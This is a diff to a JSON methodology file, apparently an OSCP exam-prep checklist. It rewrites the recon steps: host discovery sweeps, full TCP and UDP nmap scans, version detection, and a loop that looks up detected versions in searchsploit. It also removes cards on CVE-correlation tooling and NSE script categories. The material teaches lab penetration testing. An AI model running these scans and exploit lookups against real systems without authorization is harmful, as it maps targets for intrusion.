@@ -319,16 +319,70 @@
  {
   "id": "v3-recon-1",
   "phase": "Standalone: Recon & Scanning",
-  "title": "Network mapping & host discovery",
-  "description": "On the exam you get specific target IPs, but in the AD set you may need to discover additional hosts on internal subnets after pivoting.",
+  "step": 1,
+  "env": "kali",
+  "kind": "check",
+  "title": "Confirm connectivity, and discover hosts only if you need to",
+  "objective": "Establish that you can actually reach the target range, and — only when you were given a subnet rather than a list of IPs — work out which hosts are alive.",
+  "description": "Connectivity first: almost every \"the box is down\" moment is a dropped VPN or a missing route, not a dead target. Host discovery is a separate question, and one you often do not need to ask.",
+  "conditional": {
+   "when": "you were handed a subnet or network range. If you were assigned specific target IPs — which is the normal OSCP case — confirm connectivity and go straight to step 2."
+  },
+  "prereqs": [
+   {
+    "text": "A target address or range in the workspace",
+    "need": "target"
+   }
+  ],
   "commands": [
    {
-    "cmd": "mkdir -p scans && sudo nmap -sn $SUBNET -oG - | awk '/Up$/{print $2}' | sort -t. -k4 -n | tee scans/live-hosts.txt",
-    "explanation": "Ping sweep reduced to a clean sorted IP list in scans/live-hosts.txt, one host per line, ready for -iL"
+    "cmd": "if ip -4 addr show tun0 2>/dev/null | grep -q \"inet \"; then echo \"tun0 UP: $(ip -4 -o addr show tun0 | awk '{print $4}')\"; else echo \"tun0 has no IPv4 address - the VPN is not connected\"; fi; ip route get $IP 2>/dev/null | head -1 || echo \"no route to $IP\"",
+    "explanation": "Confirms tun0 holds an address AND that a route to the target exists — an interface can exist with no address and no route"
    },
    {
-    "cmd": "while read ip; do ttl=$(ping -c1 -W1 \"$ip\" 2>/dev/null | grep -oP 'ttl=\\K[0-9]+'); echo \"$ip ttl=$ttl\"; done < scans/live-hosts.txt | tee scans/host-summary.txt",
-    "explanation": "Turns that list into an IP + TTL table for your notes. Near-64 suggests Linux, near-128 Windows"
+    "cmd": "mkdir -p scans && sudo nmap -sn $SUBNET -oG - | awk '/Up$/{print $2}' | sort -t. -k4 -n | tee scans/live-hosts.txt",
+    "explanation": "Primary host discovery across the range, written to scans/live-hosts.txt"
+   }
+  ],
+  "expected": "The VPN check prints \"tun0 UP: <address>/24\" and a route line. The sweep prints one address per live host, lowest last-octet first. On a range where ICMP is filtered it can legitimately print nothing.",
+  "interpretation": "An empty sweep does not mean an empty network — it usually means ICMP is filtered, which is why the -PA/-PS probe variant exists in Alternatives. If the route line is missing or points at the wrong interface, stop and fix the VPN; scanning will only waste time. Discovery is about finding hosts, not ports: do not read anything into it beyond \"this address answered\".",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Live hosts identified and recorded, or connectivity confirmed to your assigned IPs"
+   },
+   {
+    "set": "done_none",
+    "when": "The range answered nothing on ICMP and the TCP-probe variant also found nothing — note it and scan your assigned IPs directly"
+   },
+   {
+    "set": "na",
+    "when": "You were given specific target IPs, so there is no range to discover"
+   },
+   {
+    "set": "blocked",
+    "when": "No tun0 address or no route — the VPN is down, fix that first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mkdir -p scans && sudo nmap -sn -PA -PS21,22,80,443,445,3389 $SUBNET -oG - | awk '/Up$/{print $2}' | sort -t. -k4 -n | tee scans/live-hosts.txt",
+    "explanation": "Discovery by TCP ACK/SYN probes instead of ICMP — use when the plain -sn sweep comes back empty"
+   },
+   {
+    "cmd": "net=$(echo \"$SUBNET\" | cut -d/ -f1 | cut -d. -f1-3); mkdir -p scans; seq 1 254 | xargs -P 64 -I{} sh -c \"ping -c1 -W1 $net.{} >/dev/null 2>&1 && echo $net.{}\" | sort -t. -k4 -n | tee scans/live-hosts.txt",
+    "explanation": "Parallel ping sweep with no nmap, 64 at a time, correctly sorted",
+    "note": "Rewritten: the previous version hardcoded 10.10.10.x, printed job-control notices, and piped `wait` into sort so the output was never actually sorted. This version derives the network from $SUBNET and uses xargs -P instead of background jobs."
+   },
+   {
+    "cmd": "while read ip; do ttl=$(ping -c1 -W1 \"$ip\" 2>/dev/null | grep -oP 'ttl=\\K[0-9]+'); echo \"$ip ttl=$ttl\"; done < scans/live-hosts.txt | tee scans/host-ttl.txt",
+    "explanation": "Rough OS guess per host from the TTL (~64 Linux, ~128 Windows)",
+    "note": "A hint only. TTL is decremented by each hop and can be set arbitrarily, so never let it override what the service scan tells you."
+   },
+   {
+    "cmd": "sudo arp-scan -I eth0 -l | tee scans/arp-scan.txt",
+    "explanation": "Layer-2 discovery, which finds hosts that drop all IP probes",
+    "note": "Only works on a local Ethernet segment, and only with the right -I interface. Across a routed VPN tunnel (tun0) there is no ARP, so this returns nothing useful — check your interface with `ip -4 addr` first."
    }
   ],
   "links": [
@@ -368,68 +422,80 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ],
-  "kind": "check",
-  "objective": "Establish which hosts on this subnet are actually alive, and get a rough OS guess for each, before committing scan time to any of them.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "A subnet in scope. On the exam you are handed specific IPs, so this applies to internal ranges reached after a pivot.",
-    "need": "hosts"
-   },
-   {
-    "text": "Edit the 10.10.10.0/24 in these commands to the range you are actually sweeping."
-   }
-  ],
-  "expected": "scans/live-hosts.txt holds one bare IP per line, lowest last octet first. scans/host-summary.txt holds lines like 10.10.10.5 ttl=64. nmap's own stderr will say how many hosts are up out of how many scanned.",
-  "interpretation": "A host missing from the sweep is not proof it is down. The plain -sn sweep is ICMP plus a couple of probes, and a Windows host with the firewall on will simply not answer, so an empty or short list on a range you know is populated means switch to the multi-probe version, not that the range is empty. TTL is a hint only: each router on the path decrements it, so over a VPN you will usually see 63 for Linux and 127 for Windows rather than 64 and 128 - read it as near-64 versus near-128. An empty ttl= field in the summary means that host did not answer ICMP even though the sweep found it, which is itself a Windows hint. The ARP alternative only sees hosts on the same layer-2 segment, so it returns nothing useful across a tun0 VPN link. The time-waster here is sweeping a /24 twice with different tools instead of starting a full port scan on the hosts you already found.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Live hosts recorded in scans/live-hosts.txt - carry them into the full TCP port scan"
-   },
-   {
-    "set": "done_none",
-    "when": "Sweep completed cleanly and only your already-known targets replied - the subnet holds nothing new, this is COMPLETE"
-   },
-   {
-    "set": "review",
-    "when": "Sweep returned nothing but you have reason to believe hosts are there - rerun with the multi-probe discovery before concluding"
-   },
-   {
-    "set": "blocked",
-    "when": "No route to the range, or the interface does not exist - fix the pivot or VPN first"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "mkdir -p scans && sudo nmap -sn -PA -PS21,22,80,443,445,3389 $SUBNET -oG - | awk '/Up$/{print $2}' | sort -t. -k4 -n | tee scans/live-hosts.txt",
-    "explanation": "Multi-probe discovery (TCP ACK plus SYN to common ports) - use this when the plain ping sweep comes back short, because it finds hosts that drop ICMP"
-   },
-   {
-    "cmd": "sudo arp-scan -I eth0 -l | tee scans/arp-scan.txt",
-    "explanation": "ARP sweep of the local segment, which also shows MAC vendors",
-    "note": "Layer 2 only. Set -I to the right interface, and expect nothing useful over a tun0 VPN since ARP does not cross the tunnel."
-   },
-   {
-    "cmd": "for i in $(seq 1 254); do (ping -c 1 -W 1 10.10.10.$i &>/dev/null && echo \"10.10.10.$i\") & done; wait | sort -t. -k4 -n",
-    "explanation": "Pure-bash parallel ping sweep for a pivot host that has no nmap and no root",
-    "note": "ICMP only, so it misses anything that drops ping. Edit the hardcoded prefix."
-   }
-  ],
-  "conditional": {
-   "when": "you have a subnet to sweep rather than a single assigned IP (after a pivot, or when mapping the AD set)"
-  }
+  ]
  },
  {
   "id": "v3-sa-0",
   "phase": "Standalone: Recon & Scanning",
+  "step": 2,
+  "env": "kali",
+  "kind": "check",
   "title": "Full TCP port scan",
-  "description": "Start with a fast scan of all 65535 TCP ports. This is the foundation — missing a port means missing an attack vector. Run this first on every standalone machine. Use multiple techniques if the first misses ports.",
+  "objective": "Establish the complete set of open TCP ports, so that no service is missed because it sits outside the top 1000.",
+  "description": "Every later decision depends on this list being complete. Scan all 65535 ports once, properly, rather than scanning the common ones repeatedly.",
+  "prereqs": [
+   {
+    "text": "A reachable target address",
+    "need": "target"
+   }
+  ],
   "commands": [
    {
+    "cmd": "mkdir -p scans && sudo nmap -Pn --reason -p- --min-rate 1000 -oA scans/alltcp $IP",
+    "explanation": "Full TCP SYN scan of all 65535 ports at a rate that stays reliable over a VPN"
+   },
+   {
+    "cmd": "mkdir -p scans && sudo nmap -Pn -p- --min-rate 1000 -oA scans/alltcp $IP >/dev/null; ports=$(grep -E '^[0-9]+/tcp[[:space:]]+open[[:space:]]' scans/alltcp.nmap | cut -d/ -f1 | paste -sd,); if [ -z \"$ports\" ]; then echo \"NO open TCP ports parsed - check the scan finished and the host is reachable\"; else echo \"OPEN PORTS: $ports\"; fi",
+    "explanation": "Re-runs the scan quietly and prints a comma-separated list of the OPEN ports, ready to paste into the -p of the next step"
+   }
+  ],
+  "expected": "A PORT/STATE/SERVICE/REASON table listing only the ports that responded, and files scans/alltcp.{nmap,gnmap,xml}. The extraction command prints \"OPEN PORTS: 22,80,445\" or an explicit message when nothing was open.",
+  "interpretation": "Only \"open\" counts. \"closed\" means something answered with a reset, \"filtered\" means nothing came back at all, and the two have very different causes — a wholly filtered result usually means the host is down or the VPN dropped, not that the box is hardened. If the scan reports all 65535 ports filtered, go back to the connectivity check in step 1 before scanning again. --min-rate is a floor, not a target: 1000 is a reliable default over a lab VPN, and the faster variant in Alternatives trades reliability for time, which on a scored exam is rarely worth it.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Open ports identified and recorded against this host — tick them in the service panel so the relevant guides surface"
+   },
+   {
+    "set": "done_none",
+    "when": "The scan completed and genuinely no TCP port is open — rare, so confirm with the connect scan before believing it"
+   },
+   {
+    "set": "review",
+    "when": "Everything came back filtered — treat as inconclusive and re-check connectivity"
+   },
+   {
+    "set": "blocked",
+    "when": "The scan will not run or the VPN is down"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mkdir -p scans && nmap -Pn --reason -p- -sT --min-rate 5000 $IP -oA scans/alltcp-connect",
+    "explanation": "Full TCP connect scan — use when SYN scanning is unavailable (no root) or gives inconsistent results"
+   },
+   {
     "cmd": "mkdir -p scans && sudo nmap -Pn --reason -p- --min-rate 10000 -oA scans/alltcp $IP",
-    "explanation": "Full 65535-port SYN scan at speed, saved in all three formats. This is your first move on every box"
+    "explanation": "The fast variant",
+    "note": "Aggressive for a VPN: at this rate nmap will drop probes and silently miss open ports. Use it for a first look under time pressure, then confirm with the reliable scan above."
+   },
+   {
+    "cmd": "mkdir -p scans && rustscan -a $IP --ulimit 5000 -- -sCV -oA scans/rustscan",
+    "explanation": "RustScan finds the open ports quickly and hands them to nmap for -sCV in one pass"
+   },
+   {
+    "cmd": "mkdir -p scans && masscan -p1-65535 $IP --rate=1000 -oG scans/masscan.txt",
+    "explanation": "masscan over the full range",
+    "note": "Rarely worth it against a single host — it is built for large ranges, and its results still need confirming with nmap."
+   },
+   {
+    "cmd": "nmap -Pn -p 445,3389,5985,80 --reason $IP",
+    "explanation": "Quick probe of the ports that matter most, when you need an answer immediately"
+   },
+   {
+    "cmd": "ping -c2 -W2 $IP; nc -zvw3 $IP 445 2>&1 | tail -1",
+    "explanation": "Reachability check from two angles",
+    "note": "Neither failing proves the host is down: ICMP is often filtered and 445 may simply be closed. Read this alongside the route check in step 1."
    }
   ],
   "links": [
@@ -465,242 +531,59 @@
     "label": "Network Scanning with Nmap",
     "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
    }
-  ],
-  "kind": "check",
-  "objective": "Establish the complete list of open TCP ports on this host, so that nothing is enumerated against a port list you only assumed.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "Target IP set",
-    "need": "target"
-   },
-   {
-    "text": "VPN up and the target reachable - confirm this before blaming the box"
-   }
-  ],
-  "expected": "An nmap PORT/STATE/SERVICE/REASON table, lines like 22/tcp open ssh syn-ack ttl 63, plus scans/alltcp.nmap, .gnmap and .xml on disk. The run ends with a line stating how many ports were scanned and how many were not shown (closed or filtered).",
-  "interpretation": "Three states, three different meanings. open means something answered. closed means the host answered with a RST - the host is alive and nothing is listening there. filtered means no answer at all, which is a firewall or a dead path and tells you nothing about the port. Confusing filtered with closed is the single biggest time sink at this stage: if all 65535 ports come back filtered the problem is almost certainly your side, so check the VPN interface and run the --reason triage before rescanning. --min-rate 10000 trades accuracy for speed, and on a lossy VPN it can drop a genuinely open port, so if the service enumeration later contradicts the scan, rerun without the rate forcing or as a connect scan. A result of 'host seems down' cannot happen here because -Pn is already set, which also means the two full-port commands below differ only in output filename. This scan covers TCP only - UDP is a separate, slower job and SNMP, TFTP and NFS live there.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Open ports recorded - tick them and move to the targeted service and version scan"
-   },
-   {
-    "set": "done_none",
-    "when": "Scan completed and every port is reported closed (the host answered with RST) - TCP offers nothing, go to the UDP scan"
-   },
-   {
-    "set": "review",
-    "when": "All ports filtered, or suspiciously few ports for the box type - run the --reason and reachability checks before trusting this"
-   },
-   {
-    "set": "blocked",
-    "when": "No tun0 / no response at all on any probe - the VPN is down or the machine is stopped, revert it rather than scanning harder"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "mkdir -p scans; ports=$(sudo nmap -Pn --reason -p- --min-rate 10000 $IP 2>/dev/null | grep ^[0-9] | cut -d/ -f1 | tr '\\n' ',' | sed 's/,$//'); echo \"Open ports: $ports\"; nmap -Pn --reason -sCV -p $ports -oA scans/service-auto $IP",
-    "explanation": "Same full scan, then automatically re-scans exactly the open ports with -sCV. The shortest path from an IP to a service map, if you trust the one-liner",
-    "note": "The port list is parsed out of the first scan's text output, so if that scan is empty or malformed the second scan silently runs against nothing."
-   },
-   {
-    "cmd": "mkdir -p scans && nmap -Pn --reason -p- -sT --min-rate 5000 $IP -oA scans/alltcp-connect",
-    "explanation": "Full TCP connect scan - use it when you have no root, or to confirm a port the SYN scan reported oddly"
-   },
-   {
-    "cmd": "nmap -Pn -p 445,3389,5985,80 --reason $IP",
-    "explanation": "Everything filtered? Run this. --reason prints why each port got its state: no-response means nothing is reaching the host, while admin-prohibited or reset means the host is alive and a firewall is answering"
-   },
-   {
-    "cmd": "ip -4 addr show tun0 2>/dev/null || echo 'NO tun0 - VPN IS DOWN'",
-    "explanation": "Confirms the VPN interface exists. No tun0 means every scan will come back filtered no matter what you change"
-   },
-   {
-    "cmd": "ping -c2 -W2 $IP; nc -zvw3 $IP 445 2>&1 | tail -1",
-    "explanation": "Two independent reachability checks. Ping failing and nc timing out and --reason saying no-response together mean the box is stopped or reverting"
-   },
-   {
-    "cmd": "mkdir -p scans && sudo nmap -Pn --reason -p- --min-rate 10000 -oA scans/alltcp-noping $IP",
-    "explanation": "Identical scan to the primary one, only the output filename differs - -Pn is already set there, so there is no extra host-discovery skip to gain"
-   },
-   {
-    "cmd": "mkdir -p scans && rustscan -a $IP --ulimit 5000 -- -sCV -oA scans/rustscan",
-    "explanation": "Rustscan finds the open ports very fast and hands them to nmap for -sCV",
-    "note": "Not part of a stock Kali install - check with `which rustscan` and install it before the exam, not during."
-   },
-   {
-    "cmd": "mkdir -p scans && masscan -p1-65535 $IP --rate=1000 -oG scans/masscan.txt",
-    "explanation": "Masscan for very fast port discovery, then re-scan the hits with nmap for versions",
-    "note": "Not installed by default. Masscan reports ports, not versions, and at higher rates it loses packets - always confirm its findings with nmap."
-   }
-  ]
- },
- {
-  "id": "v3-recon-searchmap",
-  "phase": "Standalone: Recon & Scanning",
-  "title": "searchmap — CVE correlation & exploit mapping (run after scan)",
-  "description": "Immediately after your port scan, run searchmap. It correlates every discovered service against NVD (CVEs), EPSS (exploit probability), CISA KEV (actively exploited), and Exploit-DB (public exploits). Outputs a ranked attack surface — highest-value targets first with copy-paste exploit commands. Run this BEFORE manual enumeration so you know where to focus.",
-  "commands": [
-   {
-    "cmd": "searchmap $IP",
-    "explanation": "Scan the target and correlate every discovered service in one step"
-   },
-   {
-    "cmd": "searchmap --xml scans/alltcp.xml",
-    "explanation": "Correlate against a scan you already have - no re-scanning, so this is the one to use right after your full TCP scan"
-   }
-  ],
-  "links": [],
-  "tools": [
-   {
-    "label": "searchmap GitHub",
-    "url": "https://github.com/SoulReap3r/searchmap"
-   }
-  ],
-  "guides": [],
-  "kind": "check",
-  "objective": "Turn the service and version list from your scan into a ranked list of candidate vulnerabilities, so that manual enumeration starts at the most promising service rather than at port 21.",
-  "env": "kali",
-  "prereqs": [
-   {
-    "text": "Target IP set",
-    "need": "target"
-   },
-   {
-    "text": "A port scan to work from, either let searchmap scan or point it at your saved nmap XML",
-    "need": "scan"
-   }
-  ],
-  "expected": "A ranked list of discovered services with correlated CVE identifiers, severity and exploit availability, highest-value first. Services with no known public issue appear with nothing attached, or are omitted.",
-  "interpretation": "This output is a list of hypotheses, not findings. A CVE lines up with a version banner, and banners lie - a backported or distro-patched package keeps the old version string while the bug is fixed, so a high-ranked CVE here can be a dead end, and an unpatched service can show nothing because nmap misread the version. Treat the ranking as the order to spend your attention in, and confirm each candidate against the service itself. The exploit-probability and known-exploited flags describe the internet at large, not an exam machine built to be solved a particular way, so a quiet web app with a weak login form will often beat the top-ranked CVE. If the correlation sources need network access and you have none, you will get empty or partial results - that is a tool problem, not a clean finding, so mark it inconclusive rather than no-findings.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "One or more credible version-matched candidates to try - work them in rank order"
-   },
-   {
-    "set": "done_none",
-    "when": "Ran cleanly across every discovered service and nothing correlated - the way in is configuration, credentials or the web app, not a CVE"
-   },
-   {
-    "set": "review",
-    "when": "Output empty or truncated because lookups failed, or every hit is version-ambiguous - verify versions by hand"
-   },
-   {
-    "set": "blocked",
-    "when": "Tool not installed or will not run - fall back to searchsploit against each version banner"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "searchmap $IP -v",
-    "explanation": "Verbose - adds medium and low severity entries plus enumeration hints"
-   },
-   {
-    "cmd": "searchmap $IP --deep-enum",
-    "explanation": "Includes the credentialed enumeration steps in the output",
-    "note": "Only worth running once you actually hold a credential."
-   },
-   {
-    "cmd": "searchmap $IP --format html -o report.html",
-    "explanation": "Writes an HTML report, useful for pasting evidence into the exam report"
-   },
-   {
-    "cmd": "searchmap cve CVE-2021-41773",
-    "explanation": "Look up one CVE in detail - scoring, exploit availability, affected versions"
-   },
-   {
-    "cmd": "searchmap research 'Apache httpd 2.4.49'",
-    "explanation": "Research a product and version without scanning anything"
-   }
-  ],
-  "install": "searchmap is not a stock Kali package. Install it from https://github.com/SoulReap3r/searchmap before the exam."
- },
- {
-  "id": "v3-recon-0",
-  "phase": "Standalone: Recon & Scanning",
-  "title": "Nmap script categories — when to use each",
-  "description": "Nmap has hundreds of NSE scripts in categories. Know which to run and when. Default runs on -sC. Add vuln for CVE checks, auth for login tests, brute for credential attacks.",
-  "commands": [
-   {
-    "cmd": "nmap -Pn --reason --script=default -p <PORTS> $IP",
-    "explanation": "The default category, identical to -sC: safe enumeration and version probes"
-   }
-  ],
-  "links": [
-   {
-    "label": "Nmap Reference Guide",
-    "url": "https://nmap.org/book/man.html"
-   },
-   {
-    "label": "HackTricks – Nmap",
-    "url": "https://book.hacktricks.wiki/en/generic-methodologies-and-resources/pentesting-network/index.html"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Nmap NSE scripts",
-    "url": "https://github.com/nmap/nmap/tree/master/scripts"
-   },
-   {
-    "label": "Nmap",
-    "url": "https://github.com/nmap/nmap"
-   }
-  ],
-  "guides": [
-   {
-    "label": "OSCP Notes: Recon & Methodology",
-    "url": "https://medium.com/@TheHuskyHacker/oscp-notes-recon-and-methodology-initial-access-cheatsheet-f2c0daf1f34c"
-   },
-   {
-    "label": "Network Scanning with Nmap",
-    "url": "https://www.hackingarticles.in/network-scanning-using-nmap-beginner-guide/"
-   },
-   {
-    "label": "Nmap Firewall Scan Guide",
-    "url": "https://www.hackingarticles.in/a-detailed-guide-on-nmap-firewall-scan/"
-   }
-  ],
-  "kind": "reference",
-  "objective": "Know which NSE script category answers which question, so you pick one deliberately instead of running --script=all and waiting.",
-  "env": "kali",
-  "expected": "Script output appears indented under the port it relates to, for example an http-title line under 80/tcp or an smb-os-discovery block under 445/tcp. Scripts that find nothing print nothing at all.",
-  "interpretation": "default is what -sC already gives you, so if you have run -sCV you have run this. vuln is the slow one and it is also the one that produces confident-looking output from version numbers alone, so verify any hit before building an exploit around it. Scripts that find nothing are silent, which means absence of a script block is not a negative result - it can equally mean the script did not run because the port was not detected as that service. auth and brute touch login mechanisms: brute in particular is slow and can lock accounts, so do not reach for it as an enumeration step. Listing the script directory for a service name is the fastest way to find the one targeted script worth running on an unusual port.",
-  "alternatives": [
-   {
-    "cmd": "nmap -Pn --reason --script=vuln -p <PORTS> $IP",
-    "explanation": "The vuln category - version-based checks for known issues such as EternalBlue or Heartbleed",
-    "note": "Slow, and prone to reporting on version strings rather than on tested behaviour. Confirm before you act on a hit."
-   },
-   {
-    "cmd": "nmap -Pn --reason --script=auth -p <PORTS> $IP",
-    "explanation": "The auth category - anonymous access, default credentials, which auth methods are offered",
-    "note": "Touches authentication. Keep it off anything with a lockout policy."
-   },
-   {
-    "cmd": "nmap -Pn --reason --script='safe and discovery' -p <PORTS> $IP",
-    "explanation": "Safe discovery scripts only - deeper enumeration without intrusive checks"
-   },
-   {
-    "cmd": "ls /usr/share/nmap/scripts/ | grep <service>",
-    "explanation": "List the scripts that exist for one service, then pick the targeted one rather than a whole category"
-   }
   ]
  },
  {
   "id": "v3-sa-1",
   "phase": "Standalone: Recon & Scanning",
-  "title": "Targeted service version & script scan",
-  "description": "Once you know which ports are open, run a detailed version and script scan against ONLY those ports. This gives you service versions, runs default NSE scripts, and often reveals quick wins like anonymous FTP or default creds.",
+  "step": 3,
+  "env": "kali",
+  "kind": "check",
+  "title": "Targeted service and version detection",
+  "objective": "Establish exactly what software and version sits behind each open port, because the version string is what every exploit search keys on.",
+  "description": "Run this against the port list from step 2, not against everything. This is the single most valuable scan in the whole methodology.",
+  "prereqs": [
+   {
+    "text": "Open TCP ports identified in step 2",
+    "need": "scan"
+   }
+  ],
   "commands": [
    {
     "cmd": "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> -oA scans/targeted $IP",
-    "explanation": "Service and version detection plus default scripts, on just the ports you found open. The scan you will read the most"
+    "explanation": "Version detection plus the default NSE scripts, against the open ports only"
+   }
+  ],
+  "expected": "Each open port annotated with a product and version, and default-script output underneath — HTTP titles, SMB signing and OS guess, certificate names, anonymous FTP. <PORTS> fills in from the ports you ticked for this host.",
+  "interpretation": "A precise version is a finding; \"tcpwrapped\" or a bare service name is not, and means you should probe that port by hand. Read the script output, not just the version column — an HTTP title naming an application, or SMB signing being disabled, is often more useful than the banner. Where nmap reports a version it is inferring from behaviour, so treat it as strong evidence rather than proof, and confirm before committing to a version-specific exploit.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Products and versions identified for every open port and recorded"
    },
    {
-    "cmd": "sudo nmap -Pn --reason -sU --top-ports 50 --min-rate 5000 -oA scans/udp-top50 $IP",
-    "explanation": "Quick UDP pass over the top 50 ports. SNMP (161), TFTP (69) and NFS (2049) only show up here"
+    "set": "review",
+    "when": "One or more ports came back tcpwrapped or unidentified — probe those by hand before moving on"
+   },
+   {
+    "set": "blocked",
+    "when": "The scan cannot complete against this host"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> --script=default,vuln -oA scans/vuln $IP",
+    "explanation": "Adds the vuln category on top of version detection",
+    "note": "Slow, and prone to false positives. Run it once the obvious routes are exhausted, and verify anything it reports."
+   },
+   {
+    "cmd": "nmap -Pn --reason --script=banner -p <PORTS> $IP",
+    "explanation": "Grabs raw banners where -sCV could not identify the service"
+   },
+   {
+    "cmd": "mkdir -p scans && nmap -Pn -sCV -p <PORTS> -oA scans/targeted $IP >/dev/null; awk '/^[0-9]+\\/tcp[ \\t]+open[ \\t]/{ $1=\"\"; $2=\"\"; $3=\"\"; sub(/^[ \\t]+/,\"\"); if (length($0)>3) print }' scans/targeted.nmap | sort -u | while IFS= read -r v; do echo \"== $v\"; searchsploit $(echo \"$v\" | awk '{print $1, $2}') 2>/dev/null | sed -n '1,6p'; done",
+    "explanation": "Scans, extracts each service version, and queries SearchSploit for each one",
+    "note": "Rewritten: the previous version kept --reason in the same command it parsed. --reason inserts a REASON column between STATE and SERVICE, which shifted every field and fed the service name into SearchSploit instead of the product version. This version drops --reason from the parsed scan and reads the saved .nmap file."
    }
   ],
   "links": [
@@ -740,74 +623,103 @@
     "label": "Nmap Firewall Scan Guide",
     "url": "https://www.hackingarticles.in/a-detailed-guide-on-nmap-firewall-scan/"
    }
-  ],
-  "kind": "check",
-  "objective": "Establish exactly what software and version is behind each open port, because the version banner is what every exploit search depends on.",
+  ]
+ },
+ {
+  "id": "v4-recon-udp",
+  "phase": "Standalone: Recon & Scanning",
+  "step": 4,
   "env": "kali",
+  "kind": "check",
+  "title": "UDP scanning",
+  "objective": "Find the UDP services worth enumerating — chiefly SNMP, TFTP, DNS and IKE — without spending an hour on a full UDP sweep.",
+  "description": "Split out from the service scan because UDP behaves nothing like TCP and needs its own expectations. A top-50 sweep covers everything that realistically matters on an OSCP box.",
+  "conditional": {
+   "when": "the TCP results have not already given you a way in. UDP is worth a single top-ports pass on most boxes, but it is rarely where the answer is."
+  },
   "prereqs": [
    {
-    "text": "A full TCP port scan recorded, so <PORTS> can be filled with the real open ports",
-    "need": "scan"
+    "text": "A reachable target",
+    "need": "target"
    },
    {
-    "text": "Target IP set",
-    "need": "target"
+    "text": "root, because UDP scanning needs raw sockets"
    }
   ],
-  "expected": "For each port, a service name and version string, for example 80/tcp open http Apache httpd 2.4.49 ((Debian)), with NSE blocks indented underneath such as http-title, http-server-header, ssh-hostkey or smb-os-discovery. The UDP scan reports states open, closed and open|filtered.",
-  "interpretation": "This is the scan you will reread all day, so read it properly. A version with no product name, or a service shown as tcpwrapped, means nmap got a connection but no usable banner - that is not a dead port, it is a port you must poke by hand with nc or a browser. Trust the fingerprint over the port number: HTTP turns up on 8443, 10000 and 3000 far more often than the port list suggests, and anything flagged ssl/http needs the https:// scheme or every curl will fail. On the UDP side, open|filtered is the normal answer and it means nothing replied - it is not evidence the service is absent, which is exactly why a UDP finding is so often missed. UDP scanning is slow because the scanner must wait out timeouts, so start the top-50 run in another terminal and read TCP results while it works rather than sitting on it. The classic waste of exam time here is re-running -sCV against all 65535 ports: scan only the ports your full scan reported open.",
+  "commands": [
+   {
+    "cmd": "sudo nmap -Pn --reason -sU --top-ports 50 -oA scans/udp-top50 $IP",
+    "explanation": "The 50 most common UDP ports at nmap's default timing, which is what makes UDP results trustworthy"
+   }
+  ],
+  "expected": "Most ports reported open|filtered, with any genuinely open service named. This scan takes minutes, not seconds — that is normal and not a hang.",
+  "interpretation": "open|filtered is the default UDP answer and means nothing came back: it is inconclusive, not a finding, and it is why UDP scanning is slow to trust. Only a port nmap marks plainly \"open\", or one that returns a real response to a protocol probe, is worth acting on. SNMP on 161 with a guessable community string is the one UDP finding that regularly changes an OSCP box, so follow it up properly if it appears. Do not raise the rate to make this faster: UDP has no handshake, so dropped probes turn directly into missed services.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Versions captured for every open port - feed them to searchsploit and the per-service enumeration cards"
+    "when": "A UDP service is genuinely open and recorded — follow its enumeration guide"
    },
    {
     "set": "done_none",
-    "when": "Scan completed and every service is a current, generic build with no NSE findings - no version-based lead, pivot to configuration and web enumeration"
+    "when": "The sweep completed with everything open|filtered and nothing responding — a complete check"
    },
    {
-    "set": "review",
-    "when": "One or more ports show no version, or tcpwrapped - interact with them manually before calling this finished"
-   },
-   {
-    "set": "blocked",
-    "when": "Scan aborts or every port now reads filtered although the full scan found them open - recheck the VPN and the target state"
+    "set": "na",
+    "when": "TCP already gave you a foothold and UDP is not needed"
    }
   ],
   "alternatives": [
    {
-    "cmd": "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> --script=default,vuln -oA scans/vuln $IP",
-    "explanation": "Same targeted scan with the vuln scripts added - version-based checks on the services you found"
-   },
-   {
     "cmd": "sudo nmap -Pn --reason -sU -p 161,162,69,123,500 -sCV -oA scans/udp-targeted $IP",
-    "explanation": "A narrower UDP list when the top-50 pass is too slow to sit through",
-    "note": "Covers only these five ports, so it is a shortcut, not a substitute for the top-50 pass."
-   },
-   {
-    "cmd": "nmap -Pn --reason --script=banner -p <PORTS> $IP",
-    "explanation": "Banner grab only - occasionally names an application that -sV reports generically"
-   },
-   {
-    "cmd": "mkdir -p scans && nmap -Pn --reason -sCV -p <PORTS> -oA scans/targeted $IP && echo '--- SEARCHSPLOIT RESULTS ---' && grep -oP '\\d+/\\w+\\s+open\\s+\\S+\\s+.*' scans/targeted.nmap | while read line; do svc=$(echo $line | awk '{print $3, $4}'); echo \"=== $svc ===\"; searchsploit --colour \"$svc\" 2>/dev/null | head -5; done",
-    "explanation": "Scan and then run searchsploit against each discovered service, so exploit candidates appear while you read the scan",
-    "note": "The service name is cut out of the text output with awk, and the --reason column in this command shifts those fields, so the extracted service string can be wrong or empty. Treat a silent result as a parsing failure, not as no exploits, and confirm with searchsploit by hand."
+    "explanation": "Version detection against the named UDP ports — the focused follow-up once the top-50 sweep flags something"
    }
-  ]
+  ],
+  "links": [],
+  "tools": []
  },
  {
   "id": "v3-sa-2",
   "phase": "Standalone: Recon & Scanning",
+  "step": 5,
+  "env": "kali",
+  "kind": "check",
   "title": "Identify the operating system",
